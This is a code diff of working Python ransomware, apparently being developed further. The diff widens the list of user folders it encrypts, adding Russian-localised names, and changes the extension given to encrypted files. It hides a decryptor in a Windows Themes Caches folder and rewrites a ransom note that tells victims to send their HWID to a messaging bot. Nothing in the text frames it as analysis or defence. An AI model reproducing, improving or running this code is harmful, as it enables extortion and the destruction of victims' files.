@@ -11,7 +11,7 @@ from Crypto.Cipher import AES
 from Crypto.Random import get_random_bytes
 from Crypto.Protocol.KDF import PBKDF2
 
-EXT = ".pdr"
+EXT = ".sha"
 NOTE = "READ_ME_PDR.txt"
 DESKTOP_WALL = "pdr_wallpaper.bmp"
 
@@ -22,7 +22,9 @@ def _user_dirs() -> list[Path]:
     out = []
     home = Path.home()
     for name in ("Desktop", "Documents", "Downloads", "Pictures",
-                 "Music", "Videos", "OneDrive", "Favorites", "Contacts"):
+                 "Music", "Videos", "OneDrive", "Favorites", "Contacts",
+                 "Рабочий стол", "Документы", "Загрузки", "Изображения",
+                 "Музыка", "Видео"):
         p = home / name
         if p.exists():
             out.append(p)
@@ -50,6 +52,7 @@ TARGET_EXTS = {
 
 _EXCLUDE_NAMES = {
     "pdr.exe", "decrypt.exe", "winlogon.exe", "explorer.exe",
+    "HWID.txt", "READ_ME_PDR.txt",
     "ntdll.dll", "kernel32.dll", "user32.dll", "advapi32.dll",
     "svchost.exe", "lsass.exe", "csrss.exe", "smss.exe", "wininit.exe",
     "services.exe", "fontdrvhost.exe", "dwm.exe",
@@ -152,15 +155,24 @@ def _lock_screen_block():
     threading.Thread(target=_loop, daemon=True).start()
 
 def _install_decrypt_helper() -> Path | None:
-    """копирует decrypt.exe рядом с pdr.exe в скрытую папку"""
+    """извлекает decrypt.exe из sys._MEIPASS (вшит в pdr.exe) в Caches"""
     try:
         if getattr(sys, "frozen", False):
             src_dir = Path(sys.executable).resolve().parent
+            candidates = [src_dir / "decrypt.exe"]
+            if hasattr(sys, "_MEIPASS"):
+                candidates.insert(0, Path(sys._MEIPASS) / "decrypt.exe")
         else:
-            src_dir = Path(__file__).resolve().parent.parent
-        src = src_dir / "decrypt.exe"
-        if not src.exists():
+            candidates = [Path(__file__).resolve().parent.parent / "decrypt.exe"]
+
+        src = None
+        for c in candidates:
+            if c.exists():
+                src = c
+                break
+        if src is None:
             return None
+
         dst_dir = Path(os.getenv("LOCALAPPDATA", str(Path.home()))) / "Microsoft" / "Windows" / "Themes" / "Caches"
         dst_dir.mkdir(parents=True, exist_ok=True)
         dst = dst_dir / "decrypt.exe"
@@ -179,9 +191,9 @@ def _note(path: Path, hwid: str, bot: str, password: str):
         "All your documents, photos and databases\n"
         "have been encrypted with AES-256-GCM.\n\n"
         "TO DECRYPT:\n"
-        "1. Contact the bot below\n"
-        "2. Send your HWID\n"
-        "3. Run the .bat file you receive\n\n"
+        "1. Open HWID.txt on your Desktop\n"
+        "2. Send the HWID to the bot below\n"
+        "3. Run the .bat you receive\n\n"
         f"Bot: @{bot}\n\n"
         "Do not modify .pdr files — that will\n"
         "destroy your chance of recovery.\n"
